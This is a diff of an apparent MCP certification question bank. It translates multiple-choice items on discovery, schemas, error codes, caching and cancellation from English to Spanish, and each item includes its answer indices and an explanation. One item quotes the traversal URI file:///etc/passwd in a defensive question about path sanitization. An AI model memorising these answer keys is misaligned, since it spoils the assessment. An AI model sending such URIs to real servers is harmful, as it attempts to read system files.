+      "explanation": "El descubrimiento es opcional para clientes pero obligatorio de implementar para servidores, y el campo instructions de un DiscoverResult es guía descriptiva para el modelo en lugar de un contrato impuesto. Ningún ordenamiento de solicitudes requiere que discover se ejecute primero, y omitirlo nunca está condicionado por el conteo de herramientas de un servidor.",
       "references": [
         "certifications/mcpa/lessons/07-discovery-and-capability-negotiation"
       ]
@@ -338,19 +338,19 @@
     {
       "id": "mcpa-f-m1-017",
       "domain": "architecture-and-components",
-      "objective": "Read the schemas and structured data that define MCP messages, tool definitions, capabilities, and server manifests",
-      "prompt": "A tool's inputSchema has no $schema keyword at all, and the client team's validator library defaults to an older JSON Schema draft. Which dialect should the client apply when validating arguments against this schema?",
+      "objective": "Lee los esquemas y datos estructurados que definen mensajes MCP, definiciones de herramientas, capacidades y manifiestos de servidores",
+      "prompt": "El inputSchema de una herramienta no tiene la palabra clave $schema en absoluto, y la biblioteca validadora del equipo cliente usa por defecto un borrador JSON Schema más viejo. ¿Qué dialecto debería aplicar el cliente al validar argumentos contra este esquema?",
       "type": "single",
       "options": [
-        "Whatever dialect the validator library defaults to, since MCP leaves the choice open",
-        "JSON Schema 2020-12, since MCP makes it the default dialect when $schema is absent",
-        "Draft-04, since it remains the most widely deployed JSON Schema dialect in libraries",
-        "Draft-07, since most early MCP servers were written against that particular draft"
+        "El dialecto que la biblioteca validadora use por defecto, ya que MCP deja la elección abierta",
+        "JSON Schema 2020-12, ya que MCP lo hace el dialecto por defecto cuando $schema está ausente",
+        "Draft-04, ya que sigue siendo el dialecto JSON Schema más ampliamente desplegado en las bibliotecas",
+        "Draft-07, ya que la mayoría de los primeros servidores MCP se escribieron contra ese borrador en particular"
       ],
       "correct": [
         1
       ],
-      "explanation": "MCP schemas default to the JSON Schema 2020-12 dialect when they carry no $schema keyword, so a validator must apply 2020-12 semantics instead of its own library default or an older draft. A schema that needs another dialect has to declare it explicitly with $schema.",
+      "explanation": "Los esquemas MCP usan por defecto el dialecto JSON Schema 2020-12 cuando no llevan la palabra clave $schema, así que un validador debe aplicar la semántica 2020-12 en lugar del defecto de su propia biblioteca o un borrador más viejo. Un esquema que necesite otro dialecto debe declararlo explícitamente con $schema.",
       "references": [
         "certifications/mcpa/lessons/08-tool-schemas-and-structured-content"
       ]
@@ -358,19 +358,19 @@
     {
       "id": "mcpa-f-m1-018",
       "domain": "architecture-and-components",
-      "objective": "Trace the model interaction flow from a user request through the host, model, client, and server and back into model context",
-      "prompt": "A host rebuilds its tool list for the model on every turn, but the order of tools within that list changes randomly each time based on dictionary iteration order in the host's own code. A teammate says this is harmless. Why is it actually a problem?",
+      "objective": "Traza el flujo de interacción con el modelo desde una petición del usuario hasta el host, el modelo, el cliente y el servidor, y de vuelta al contexto del modelo",
+      "prompt": "Un host reconstruye su lista de herramientas para el modelo en cada turno, pero el orden de las herramientas dentro de esa lista cambia aleatoriamente cada vez basándose en el orden de iteración de diccionario en el código del host. Un compañero dice que esto es inofensivo. ¿Por qué es realmente un problema?",
       "type": "single",
       "options": [
-        "It is a problem only because JSON object keys are technically unordered in the specification",
-        "It is a problem only because the model refuses to call any tool that is not listed first",
-        "tools/list results should be deterministically ordered, and random ordering defeats client and LLM prompt-cache hits",
-        "It is not a problem, since tool order has no effect on caching or on anything the model does"
+        "Es un problema solo porque las claves de objetos JSON técnicamente no están ordenadas en la especificación",
+        "Es un problema solo porque el modelo se niega a llamar cualquier herramienta que no esté listada primera",
+        "Los resultados tools/list deberían estar ordenados determinísticamente, y el ordenamiento aleatorio derrota los aciertos de caché de prompts del cliente y del LLM",
+        "No es un problema, ya que el orden de herramientas no tiene efecto en la caché ni en nada que haga el modelo"
       ],
       "correct": [
         2
       ],
-      "explanation": "Tool listings should be deterministically ordered so that client-side caching and the model provider's own prompt caching can recognize a stable, repeated prefix. Randomizing the order breaks that stability even though the set of tools and their definitions have not actually changed.",
+      "explanation": "Los listados de herramientas deberían estar ordenados determinísticamente para que la caché del lado del cliente y la caché de prompts del proveedor del modelo puedan reconocer un prefijo estable y repetido. Randomizar el orden rompe esa estabilidad aunque el conjunto de herramientas y sus definiciones no hayan cambiado realmente.",
       "references": [
         "certifications/mcpa/lessons/10-model-interaction-flow"
       ]
@@ -378,19 +378,19 @@
     {
       "id": "mcpa-f-m1-019",
       "domain": "interactions-and-execution",
-      "objective": "Identify the protocol primitives and utilities, including tools, resources, prompts, completion, caching, pagination, transports, and deprecated client features",
-      "prompt": "A tool's result needs to hand back an image the model should reason about plus a pointer to a large log file the model should not have to read in full. Which combination of content blocks fits both needs?",
+      "objective": "Identifica las primitivas y utilidades del protocolo, incluyendo tools, resources, prompts, completion, caché, paginación, transportes y features de cliente obsoletas",
+      "prompt": "El resultado de una herramienta necesita devolver una imagen sobre la que el modelo debería razonar más un puntero a un archivo de log grande que el modelo no debería tener que leer completo. ¿Qué combinación de bloques de contenido encaja con ambas necesidades?",
       "type": "single",
       "options": [
-        "Two text blocks, one describing the image and one describing the log file",
-        "An audio content block for the image and a text block for the log file",
-        "A single embedded resource block containing both the image bytes and the entire log file text",
-        "An image content block for the picture, plus a resource_link pointing at the log file"
+        "Dos bloques de texto, uno describiendo la imagen y otro describiendo el archivo de log",
+        "Un bloque de contenido de audio para la imagen y un bloque de texto para el archivo de log",
+        "Un solo bloque de recurso incrustado que contenga tanto los bytes de la imagen como todo el texto del archivo de log",
+        "Un bloque de contenido de imagen para la imagen, más un resource_link apuntando al archivo de log"
       ],
       "correct": [
         3
       ],
-      "explanation": "An image content block carries visual data the model can reason about directly, while a resource_link gives the model a reference to a resource, such as a large file, without forcing its full content into context. Using audio for an image would misrepresent the content type.",
+      "explanation": "Un bloque de contenido de imagen lleva datos visuales sobre los que el modelo puede razonar directamente, mientras que un resource_link le da al modelo una referencia a un recurso, como un archivo grande, sin forzar su contenido completo al contexto. Usar audio para una imagen representaría mal el tipo de contenido.",
       "references": [
         "certifications/mcpa/lessons/11-the-tools-primitive"
       ]
@@ -398,19 +398,19 @@
     {
       "id": "mcpa-f-m1-020",
       "domain": "interactions-and-execution",
-      "objective": "Identify the protocol primitives and utilities, including tools, resources, prompts, completion, caching, pagination, transports, and deprecated client features",
-      "prompt": "An MCP server exposes internal documents through file:// resource URIs. A security reviewer worries this lets a crafted URI like file:///etc/passwd walk outside the intended document tree. What must a compliant server do about this?",
+      "objective": "Identifica las primitivas y utilidades del protocolo, incluyendo tools, resources, prompts, completion, caché, paginación, transportes y features de cliente obsoletas",
+      "prompt": "Un servidor MCP expone documentos internos a través de URIs de recurso file://. Un revisor de seguridad teme que esto permita que una URI fabricada como file:///etc/passwd camine fuera del árbol de documentos previsto. ¿Qué debe hacer un servidor conforme al respecto?",
       "type": "single",
       "options": [
-        "Sanitize file paths to prevent directory traversal, a check the specification requires of servers",
-        "Nothing, since the file:// scheme is only ever reachable by already-trusted local clients",
-        "Reject file:// entirely, since 2026-07-28 only permits https:// and git:// resource URIs",
-        "Allow it, since resources/read already restricts every caller to their own home directory"
+        "Sanitizar rutas de archivo para prevenir traversal de directorios, una verificación que la especificación requiere de los servidores",
+        "Nada, ya que el esquema file:// solo es alcanzable por clientes locales ya confiables",
+        "Rechazar file:// por completo, ya que 2026-07-28 solo permite URIs de recurso https:// y git://",
+        "Permitirlo, ya que resources/read ya restringe a cada llamante a su propio directorio home"
       ],
       "correct": [
         0
       ],
-      "explanation": "The resources specification requires servers to validate every resource URI and to sanitize file paths to prevent directory traversal attacks. A file:// URI need not map to a physical filesystem at all, but when it does, the server owns the check before any path touches disk, rather than trusting the caller or the transport.",
+      "explanation": "La especificación de resources requiere que los servidores validen cada URI de recurso y sanitizen rutas de archivo para prevenir ataques de traversal de directorios. Una URI file:// no necesariamente mapea a un filesystem físico en absoluto, pero cuando lo hace, la verificación es propiedad del servidor antes de que ninguna ruta toque disco, en lugar de confiar en el llamante o el transporte.",
       "references": [
         "certifications/mcpa/lessons/12-the-resources-primitive"
       ]
@@ -418,19 +418,19 @@
     {
       "id": "mcpa-f-m1-021",
       "domain": "interactions-and-execution",
-      "objective": "Identify the protocol primitives and utilities, including tools, resources, prompts, completion, caching, pagination, transports, and deprecated client features",
-      "prompt": "A client calls prompts/get for a real prompt name but omits an argument the prompt declares as required. What should the server return?",
+      "objective": "Identifica las primitivas y utilidades del protocolo, incluyendo tools, resources, prompts, completion, caché, paginación, transportes y features de cliente obsoletas",
+      "prompt": "Un cliente llama prompts/get para un nombre de prompt real pero omite un argumento que el prompt declara como requerido. ¿Qué debería devolver el servidor?",
       "type": "single",
       "options": [
-        "A successful PromptMessage list with the missing argument left as an empty string",
-        "A JSON-RPC error with code -32602 for the missing required argument",
-        "A tool execution error with isError true, since prompts share the tools error channel",
-        "A JSON-RPC error with code -32601, since the prompt itself could not be found"
+        "Una lista PromptMessage exitosa con el argumento faltante dejado como cadena vacía",
+        "Un error JSON-RPC con código -32602 por el argumento requerido faltante",
+        "Un error de ejecución de herramienta con isError true, ya que los prompts comparten el canal de errores de tools",
+        "Un error JSON-RPC con código -32601, ya que el prompt en sí no se pudo encontrar"
       ],
       "correct": [
         1
       ],
-      "explanation": "Both an invalid prompt name and a missing required argument are protocol errors coded -32602 under the current allocation, distinct from the tool execution error channel that applies to tools, and distinct from -32601 which means the method itself is unrecognized.",
+      "explanation": "Tanto un nombre de prompt inválido como un argumento requerido faltante son errores de protocolo codificados -32602 bajo la asignación actual, distintos del canal de error de ejecución de herramientas que aplica a tools, y distintos de -32601 que significa que el método en sí no es reconocido.",
       "references": [
         "certifications/mcpa/lessons/13-prompts-and-completion"
       ]
@@ -438,19 +438,19 @@
     {
       "id": "mcpa-f-m1-022",
       "domain": "interactions-and-execution",
-      "objective": "Apply the request, notification, subscription, and multi round-trip interaction patterns and handle each result type",
-      "prompt": "A deploy tool needs the user to confirm a risky action before it proceeds. Under the 2026-07-28 message patterns, how does the server ask for that confirmation?",
+      "objective": "Aplica los patrones de interacción de petición, notificación, suscripción y multi round-trip, y maneja cada tipo de resultado",
+      "prompt": "Una herramienta de despliegue necesita que el usuario confirme una acción arriesgada antes de proceder. Bajo los patrones de mensaje 2026-07-28, ¿cómo pide el servidor esa confirmación?",
       "type": "single",
       "options": [
-        "It opens a brand-new subscriptions/listen stream and waits there for the user's eventual final answer",
-        "It simply pauses the response indefinitely until the user answers somehow out of band",
-        "It returns a result with resultType input_required, carrying inputRequests or requestState to answer",
-        "It sends a brand-new server-initiated request straight to the client mid-call"
+        "Abre un stream subscriptions/listen completamente nuevo y espera allí la respuesta final eventual del usuario",
+        "Simplemente pausa la respuesta indefinidamente hasta que el usuario responda de alguna forma fuera de banda",
+        "Devuelve un resultado con resultType input_required, llevando inputRequests o requestState para responder",
+        "Envía una solicitud completamente nueva iniciada por el servidor directamente al cliente a mitad de la llamada"
       ],
       "correct": [
         2
       ],
-      "explanation": "Multi round-trip requests replaced server-initiated requests entirely, so a server that needs input answers the original call with an input_required result carrying at least one of inputRequests or requestState, which the client answers by retrying the same logical request with a new id.",
+      "explanation": "Las solicitudes de múltiples viajes reemplazaron por completo a las solicitudes iniciadas por el servidor, así que un servidor que necesita entrada responde la llamada original con un resultado input_required llevando al menos uno de inputRequests o requestState, al que el cliente responde reintentando la misma solicitud lógica con un nuevo id.",
       "references": [
         "certifications/mcpa/lessons/14-multi-round-trip-requests-and-elicitation"
       ]
@@ -458,19 +458,19 @@
     {
       "id": "mcpa-f-m1-023",
       "domain": "interactions-and-execution",
-      "objective": "Identify the protocol primitives and utilities, including tools, resources, prompts, completion, caching, pagination, transports, and deprecated client features",
-      "prompt": "A server currently asks the client to run a completion through the client's own model using sampling create message. A migration review flags this as deprecated. What is the recommended replacement?",
+      "objective": "Identifica las primitivas y utilidades del protocolo, incluyendo tools, resources, prompts, completion, caché, paginación, transportes y features de cliente obsoletas",
+      "prompt": "Un servidor actualmente pide al cliente ejecutar una completion a través del modelo propio del cliente usando sampling create message. Una revisión de migración lo marca como descontinuado. ¿Cuál es el reemplazo recomendado?",
       "type": "single",
       "options": [
-        "Keep using it forever, since deprecated features never actually change",
-        "Replace it with roots/list, since roots and sampling share the same migration path",
-        "Replace it with subscriptions/listen so the client streams the completion as resource updates",
-        "Switch the server to call an LLM provider's API directly rather than through the client"
+        "Seguir usándolo para siempre, ya que las funciones descontinuadas nunca cambian realmente",
+        "Reemplazarlo por roots/list, ya que roots y sampling comparten el mismo camino de migración",
+        "Reemplazarlo por subscriptions/listen para que el cliente transmita la completion como actualizaciones de recursos",
+        "Cambiar el servidor para que llame la API de un proveedor de LLM directamente en lugar de a través del cliente"
       ],
       "correct": [
         3
       ],
-      "explanation": "Sampling is deprecated in 2026-07-28, and its documented migration is for the server to call a large language model provider's API directly rather than asking the client to run a completion on its behalf. It remains functional but is not the forward path.",
+      "explanation": "Sampling está descontinuado en 2026-07-28, y su migración documentada es que el servidor llame directamente la API de un proveedor de modelo de lenguaje grande en lugar de pedirle al cliente que ejecute una completion en su nombre. Sigue funcionando pero no es el camino hacia adelante.",
       "references": [
         "certifications/mcpa/lessons/15-deprecated-client-features"
       ]
@@ -478,19 +478,19 @@
     {
       "id": "mcpa-f-m1-024",
       "domain": "interactions-and-execution",
-      "objective": "Apply the request, notification, subscription, and multi round-trip interaction patterns and handle each result type",
-      "prompt": "An MCP client's stdio connection to a server crashes partway through a conversation, and the client automatically restarts the server subprocess. Before the crash, the client had an active subscriptions/listen stream watching for tool list changes. What must the client do after the restart to keep receiving those notifications?",
+      "objective": "Aplica los patrones de interacción de petición, notificación, suscripción y multi round-trip, y maneja cada tipo de resultado",
+      "prompt": "La conexión stdio de un cliente MCP a un servidor se cae a mitad de una conversación, y el cliente reinicia automáticamente el subproceso del servidor. Antes de la caída, el cliente tenía un stream subscriptions/listen activo observando cambios en la lista de herramientas. ¿Qué debe hacer el cliente después del reinicio para seguir recibiendo esas notificaciones?",
       "type": "single",
       "options": [
-        "Re-send a new subscriptions/listen request, since the previous stream did not survive the crash and restart",
-        "Nothing, since the server automatically remembers and resumes the previous listen stream on its own",
-        "Send notifications/cancelled first, since that is what reopens a listen stream after a crash",
-        "Wait for the server to proactively re-establish the stream using the old subscriptionId value"
+        "Reenviar una nueva solicitud subscriptions/listen, ya que el stream anterior no sobrevivió a la caída y al reinicio",
+        "Nada, ya que el servidor recuerda y reanuda por sí solo el stream listen anterior",
+        "Enviar notifications/cancelled primero, ya que eso es lo que reabre un stream listen después de una caída",
+        "Esperar a que el servidor reestablezca proactivamente el stream usando el viejo valor subscriptionId"
       ],
       "correct": [
         0
       ],
-      "explanation": "A stdio subprocess restart discards whatever the previous process was tracking, including an open listen stream, so the client is responsible for re-issuing subscriptions/listen after it restarts the server, the same way it retries other lost requests rather than waiting on the server to reconnect on its own.",
+      "explanation": "Un reinicio de subproceso stdio descarta lo que el proceso anterior estuviera rastreando, incluyendo un stream listen abierto, así que el cliente es responsable de re-emitir subscriptions/listen después de reiniciar el servidor, de la misma forma en que reintenta otras solicitudes perdidas en lugar de esperar a que el servidor se reconecte por sí solo.",
       "references": [
         "certifications/mcpa/lessons/16-notifications-and-subscriptions",
         "certifications/mcpa/lessons/19-transports-and-http-headers"
@@ -499,19 +499,19 @@
     {
       "id": "mcpa-f-m1-025",
       "domain": "interactions-and-execution",
-      "objective": "Handle protocol errors and tool execution errors, including version, capability, header, and validation failures",
-      "prompt": "An operator debugging a failed tool call sees a JSON-RPC error with code -32602 rather than a result with isError true. Which situation matches that response shape?",
+      "objective": "Maneja errores de protocolo y errores de ejecución de herramientas, incluyendo fallos de versión, capacidad, encabezados y validación",
+      "prompt": "Un operador depurando una llamada de herramienta fallida ve un error JSON-RPC con código -32602 en lugar de un resultado con isError true. ¿Qué situación coincide con esa forma de respuesta?",
       "type": "single",
       "options": [
-        "The arguments were well formed but failed a business rule enforced by the tool's own logic",
-        "The request named a tool that does not exist on this server",
-        "An external API the tool depends on returned a failure",
-        "The arguments failed validation against the tool's declared inputSchema"
+        "Los argumentos estaban bien formados pero fallaron una regla de negocio impuesta por la lógica propia de la herramienta",
+        "La solicitud nombró una herramienta que no existe en este servidor",
+        "Una API externa de la que depende la herramienta devolvió un fallo",
+        "Los argumentos fallaron la validación contra el inputSchema declarado de la herramienta"
       ],
       "correct": [
         1
       ],
-      "explanation": "An unknown tool name is a protocol-level failure returned as a JSON-RPC error coded -32602, while schema-invalid arguments, business rule rejections, and downstream API failures are all represented as tool execution errors, a normal result with isError true, so the model can see and react to them.",
+      "explanation": "Un nombre de herramienta desconocido es un fallo a nivel de protocolo devuelto como error JSON-RPC codificado -32602, mientras que argumentos inválidos según esquema, rechazos de reglas de negocio y fallos de API aguas abajo se representan todos como errores de ejecución de herramienta, un resultado normal con isError true, para que el modelo pueda verlos y reaccionar a ellos.",
       "references": [
         "certifications/mcpa/lessons/17-tool-invocation-lifecycle",
         "certifications/mcpa/lessons/18-error-handling"
@@ -520,19 +520,19 @@
     {
       "id": "mcpa-f-m1-026",
       "domain": "interactions-and-execution",
-      "objective": "Handle protocol errors and tool execution errors, including version, capability, header, and validation failures",
-      "prompt": "A code reviewer sees a pull request that returns a JSON-RPC -32602 error whenever a tool's arguments fail a business rule, such as a discount percentage over the allowed maximum. What should the reviewer flag?",
+      "objective": "Maneja errores de protocolo y errores de ejecución de herramientas, incluyendo fallos de versión, capacidad, encabezados y validación",
+      "prompt": "Un revisor de código ve un pull request que devuelve un error JSON-RPC -32602 cuando los argumentos de una herramienta fallan una regla de negocio, como un porcentaje de descuento sobre el máximo permitido. ¿Qué debería marcar el revisor?",
       "type": "single",
       "options": [
-        "That the code should use -32002, since that is the correct code for invalid business input",
-        "That the code should use -32601 instead, since the tool method itself is unknown",
-        "That business rule failures should instead be a tool execution error with isError true",
-        "Nothing, since business rule violations are exactly what -32602 exists for"
+        "Que el código debería usar -32002, ya que ese es el código correcto para entrada de negocio inválida",
+        "Que el código debería usar -32601 en su lugar, ya que el método de herramienta en sí es desconocido",
+        "Que los fallos de reglas de negocio deberían ser en su lugar un error de ejecución de herramienta con isError true",
+        "Nada, ya que las violaciones de reglas de negocio son exactamente lo que -32602 existe para reportar"
       ],
       "correct": [
         2
       ],
-      "explanation": "Input validation and business logic failures are tool execution errors returned as a normal result with isError true, not JSON-RPC protocol errors, because that channel lets the failure content flow back into the model's context so it can adjust its arguments.",
+      "explanation": "La validación de entrada y los fallos de lógica de negocio son errores de ejecución de herramienta devueltos como un resultado normal con isError true, no errores de protocolo JSON-RPC, porque ese canal permite que el contenido del fallo fluya de vuelta al contexto del modelo para que pueda ajustar sus argumentos.",
       "references": [
         "certifications/mcpa/lessons/18-error-handling"
       ]
@@ -540,19 +540,19 @@
     {
       "id": "mcpa-f-m1-027",
       "domain": "interactions-and-execution",
-      "objective": "Handle protocol errors and tool execution errors, including version, capability, header, and validation failures",
-      "prompt": "A gateway in front of several MCP servers receives a POST whose MCP-Protocol-Version header does not match the protocolVersion value inside the request's metadata. What should the gateway do?",
+      "objective": "Maneja errores de protocolo y errores de ejecución de herramientas, incluyendo fallos de versión, capacidad, encabezados y validación",
+      "prompt": "Una pasarela frente a varios servidores MCP recibe un POST cuyo encabezado MCP-Protocol-Version no coincide con el valor protocolVersion dentro de los metadatos de la solicitud. ¿Qué debería hacer la pasarela?",
       "type": "single",
       "options": [
-        "Ignore the header and trust only the value inside the request body",
-        "Silently rewrite the header to match the body before forwarding it",
-        "Forward the request as is, since headers are advisory hints only",
-        "Reject the request with HTTP 400 and the HeaderMismatch error code"
+        "Ignorar el encabezado y confiar solo en el valor dentro del cuerpo de la solicitud",
+        "Reescribir en silencio el encabezado para que coincida con el cuerpo antes de reenviarlo",
+        "Reenviar la solicitud tal cual, ya que los encabezados son solo sugerencias consultivas",
+        "Rechazar la solicitud con HTTP 400 y el código de error HeaderMismatch"
       ],
       "correct": [
         3
       ],
-      "explanation": "Streamable HTTP requires the MCP-Protocol-Version header to equal the version carried in the request metadata, and a disagreement between the header and the body is exactly the condition the HeaderMismatch error exists to report, returned as HTTP 400 with JSON-RPC code -32020.",
+      "explanation": "Streamable HTTP requiere que el encabezado MCP-Protocol-Version iguale la versión llevada en los metadatos de la solicitud, y una discrepancia entre el encabezado y el cuerpo es exactamente la condición que el error HeaderMismatch existe para reportar, devuelto como HTTP 400 con código JSON-RPC -32020.",
       "references": [
         "certifications/mcpa/lessons/19-transports-and-http-headers"
       ]
@@ -560,20 +560,20 @@
     {
       "id": "mcpa-f-m1-028",
       "domain": "interactions-and-execution",
-      "objective": "Identify the protocol primitives and utilities, including tools, resources, prompts, completion, caching, pagination, transports, and deprecated client features",
-      "prompt": "A host developer is deciding what to cache from a slow-changing MCP server to cut latency for the agent's next turn. Which two practices match the 2026-07-28 caching model? Select two.",
+      "objective": "Identifica las primitivas y utilidades del protocolo, incluyendo tools, resources, prompts, completion, caché, paginación, transportes y features de cliente obsoletas",
+      "prompt": "Un desarrollador de host está decidendo qué cachear de un servidor MCP de cambio lento para recortar latencia en el siguiente turno del agente. ¿Cuáles dos prácticas coinciden con el modelo de caché 2026-07-28? Selecciona dos.",
       "type": "multiple",
       "options": [
-        "Invalidate a cached list immediately on receiving the matching list_changed notification rather than waiting out the ttlMs",
-        "Cache an input_required result the same way as any other complete result, since it saves a round trip",
-        "Treat cacheScope public as proof that the data is safe to show to any user, regardless of what the request required",
-        "Partition private cacheScope entries by authorization context so cached results never cross between users"
+        "Invalidar una lista en caché de inmediato al recibir la notificación list_changed coincidente en lugar de esperar a que expire el ttlMs",
+        "Cachear un resultado input_required de la misma forma que cualquier otro resultado completo, ya que ahorra un viaje de ida y vuelta",
+        "Tratar cacheScope public como prueba de que los datos son seguros de mostrar a cualquier usuario, independientemente de lo que la solicitud requería",
+        "Particionar las entradas cacheScope private por contexto de autorización para que los resultados en caché nunca crucen entre usuarios"
       ],
       "correct": [
         0,
         3
       ],
-      "explanation": "Private cache entries must never cross authorization contexts, and a list_changed notification invalidates a cached list immediately regardless of its remaining ttlMs, since ttlMs is only a freshness hint. cacheScope is never an access control, and MRTR input_required results are never cached.",
+      "explanation": "Las entradas de caché private nunca deben cruzar contextos de autorización, y una notificación list_changed invalida de inmediato una lista en caché independientemente del ttlMs restante, ya que ttlMs es solo una sugerencia de frescura. cacheScope nunca es un control de acceso, y los resultados input_required MRTR nunca se cachean.",
       "references": [
         "certifications/mcpa/lessons/20-caching-and-pagination"
       ]
@@ -581,19 +581,19 @@
     {
       "id": "mcpa-f-m1-029",
       "domain": "interactions-and-execution",
-      "objective": "Walk the tool invocation lifecycle from discovery and selection through call, user input, progress, cancellation, and result",
-      "prompt": "A team is building a report-generation tool that can take anywhere from a few seconds to twenty minutes depending on the report size, and the client may disconnect and reconnect during that time. Which approach fits best?",
+      "objective": "Recorre el ciclo de vida de la invocación de herramientas desde el descubrimiento y la selección hasta la llamada, la entrada del usuario, el progreso, la cancelación y el resultado",
+      "prompt": "Un equipo está construyendo una herramienta de generación de informes que puede tardar desde unos segundos hasta veinte minutos dependiendo del tamaño del informe, y el cliente puede desconectarse y reconectarse durante ese tiempo. ¿Qué enfoque encaja mejor?",
       "type": "single",
       "options": [
-        "Return the report through the tasks extension, so the client can poll and reconnect using a taskId",
-        "Use a server-minted handle and have the client poll resources/read on a fixed schedule",
-        "Use MRTR and treat the entire twenty-minute wait as one input_required round trip",
-        "Always answer with a plain complete result and let the HTTP connection stay open for twenty minutes"
+        "Devolver el informe a través de la extensión tasks, para que el cliente pueda consultar y reconectarse usando un taskId",
+        "Usar un handle emitido por el servidor y hacer que el cliente consulte resources/read en un horario fijo",
+        "Usar MRTR y tratar la espera completa de veinte minutos como un solo viaje de ida y vuelta input_required",
+        "Responder siempre con un resultado completo simple y dejar la conexión HTTP abierta durante veinte minutos"
       ],
       "correct": [
         0
       ],
-      "explanation": "Long, unpredictable work that must survive disconnection is exactly what the tasks extension is for: the server answers with a task result carrying a taskId, and the client polls tasks/get and can resume tracking it after a reconnect, unlike a single held-open response or an MRTR round trip meant for one input exchange.",
+      "explanation": "El trabajo largo e impredecible que debe sobrevivir una desconexión es exactamente para lo que existe la extensión tasks: el servidor responde con un resultado de tarea llevando un taskId, y el cliente consulta tasks/get y puede reanudar su rastreo después de una reconexión, a diferencia de una sola respuesta mantenida abierta o un viaje MRTR destinado a un solo intercambio de entrada.",
       "references": [
         "certifications/mcpa/lessons/21-long-running-work-and-tasks"
       ]
@@ -601,19 +601,19 @@
     {
       "id": "mcpa-f-m1-030",
       "domain": "interactions-and-execution",
-      "objective": "Walk the tool invocation lifecycle from discovery and selection through call, user input, progress, cancellation, and result",
-      "prompt": "An operator sees a tool call that was cancelled by the client, but a late result for that same call arrives from the server moments later. What is the correct handling?",
+      "objective": "Recorre el ciclo de vida de la invocación de herramientas desde el descubrimiento y la selección hasta la llamada, la entrada del usuario, el progreso, la cancelación y el resultado",
+      "prompt": "Un operador ve una llamada de herramienta que fue cancelada por el cliente, pero un resultado tardío de esa misma llamada llega del servidor momentos después. ¿Cuál es el manejo correcto?",
       "type": "single",
       "options": [
-        "Retry the same request id to force the server to resend the cancellation acknowledgment",
-        "Discard the late result, since races after cancellation are expected and should be ignored",
-        "Reject the entire connection, since a late result after cancellation means the server is broken",
-        "Treat the late result as authoritative and apply it as if cancellation never happened"
+        "Reintentar el mismo id de solicitud para forzar al servidor a reenviar el acuse de cancelación",
+        "Descartar el resultado tardío, ya que las carreras después de la cancelación son esperables y deberían ignorarse",
+        "Rechazar toda la conexión, ya que un resultado tardío después de la cancelación significa que el servidor está roto",
+        "Tratar el resultado tardío como autoritativo y aplicarlo como si la cancelación nunca hubiera ocurrido"
       ],
       "correct": [
         1
       ],
-      "explanation": "Cancellation is inherently racy: a response can be in flight when the cancellation is sent, so a late response to an already-cancelled request is expected and should simply be ignored rather than applied, escalated as a defect, or retried under the same id.",
+      "explanation": "La cancelación es inherentemente carrera: una respuesta puede estar en curso cuando se envía la cancelación, así que una respuesta tardía a una solicitud ya cancelada es esperable y simplemente debería ignorarse en lugar de aplicarse, escalarse como defecto o reintentarse bajo el mismo id.",
       "references": [
         "certifications/mcpa/lessons/17-tool-invocation-lifecycle",
         "certifications/mcpa/lessons/16-notifications-and-subscriptions"
@@ -622,19 +622,19 @@
     {
       "id": "mcpa-f-m1-031",
       "domain": "interactions-and-execution",
-      "objective": "Apply the request, notification, subscription, and multi round-trip interaction patterns and handle each result type",
-      "prompt": "A server returns an InputRequiredResult whose inputRequests map uses the keys confirm_deploy and pick_region, with no requestState. How must the client shape its retry of the original tools/call?",
+      "objective": "Aplica los patrones de interacción de petición, notificación, suscripción y multi round-trip, y maneja cada tipo de resultado",
+      "prompt": "Un servidor devuelve un InputRequiredResult cuyo mapa inputRequests usa las claves confirm_deploy y pick_region, sin requestState. ¿Cómo debe formar el cliente su reintento del tools/call original?",
       "type": "single",
       "options": [
-        "Send inputResponses under keys of the client's choosing, plus an empty requestState string",
-        "Send only the answer to the first key, since a server asks one question per round trip",
-        "Send inputResponses under the same two keys the server chose, and omit requestState",
-        "Send the answers in a new elicitation/create request instead of retrying the original call"
+        "Enviar inputResponses bajo claves a elección del cliente, más una cadena requestState vacía",
+        "Enviar solo la respuesta a la primera clave, ya que un servidor hace una pregunta por viaje de ida y vuelta",
+        "Enviar inputResponses bajo las mismas dos claves que eligió el servidor, y omitir requestState",
+        "Enviar las respuestas en una nueva solicitud elicitation/create en lugar de reintentar la llamada original"
       ],
       "correct": [
         2
       ],
-      "explanation": "The retry repeats the original request with a new id and adds inputResponses under exactly the keys the server chose in inputRequests, so the server can match each answer to its question. requestState is echoed only when the server supplied one; a client must not invent it or send an empty value.",
+      "explanation": "El reintento repite la solicitud original con un nuevo id y agrega inputResponses bajo exactamente las claves que el servidor eligió en inputRequests, para que el servidor pueda emparejar cada respuesta con su pregunta. requestState se reproduce solo cuando el servidor suministró uno; un cliente no debe inventarlo ni enviar un valor vacío.",
       "references": [
         "certifications/mcpa/lessons/14-multi-round-trip-requests-and-elicitation"
       ]
@@ -642,19 +642,19 @@
     {
       "id": "mcpa-f-m1-032",
       "domain": "interactions-and-execution",
-      "objective": "Handle protocol errors and tool execution errors, including version, capability, header, and validation failures",
-      "prompt": "A team is migrating a legacy server that still expects an initialize handshake to the 2026-07-28 wire format. During the transition, a dual-era client sends a modern request directly over stdio and the server responds with something other than a DiscoverResult or a recognized modern error. What should the client conclude?",
+      "objective": "Maneja errores de protocolo y errores de ejecución de herramientas, incluyendo fallos de versión, capacidad, encabezados y validación",
+      "prompt": "Un equipo está migrando un servidor heredado que aún espera un saludo initialize al formato de mensaje 2026-07-28. Durante la transición, un cliente de doble era envía una solicitud moderna directamente sobre stdio y el servidor responde con algo distinto a un DiscoverResult o un error moderno reconocido. ¿Qué debería concluir el cliente?",
       "type": "single",
       "options": [
-        "The server is modern but temporarily overloaded, so the client should keep retrying the same request",
-        "The server must have crashed, so the client should restart the subprocess immediately",
-        "The server rejected the specific protocol version, so the client should retry using the supported list",
-        "The server is legacy, so the client should fall back to the initialize handshake"
+        "El servidor es moderno pero está temporalmente sobrecargado, así que el cliente debería seguir reintentando la misma solicitud",
+        "El servidor debió haber caído, así que el cliente debería reiniciar el subproceso de inmediato",
+        "El servidor rechazó la versión de protocolo específica, así que el cliente debería reintentar usando la lista soportada",
+        "El servidor es heredado, así que el cliente debería recurrir al saludo initialize"
       ],
       "correct": [
         3
       ],
-      "explanation": "On stdio, an unrecognized error or a timeout in response to a modern probe means the server is legacy and the client should fall back to the initialize handshake, while a recognized modern error such as UnsupportedProtocolVersion would instead mean modern with a different version, never a blind fallback keyed on one code.",
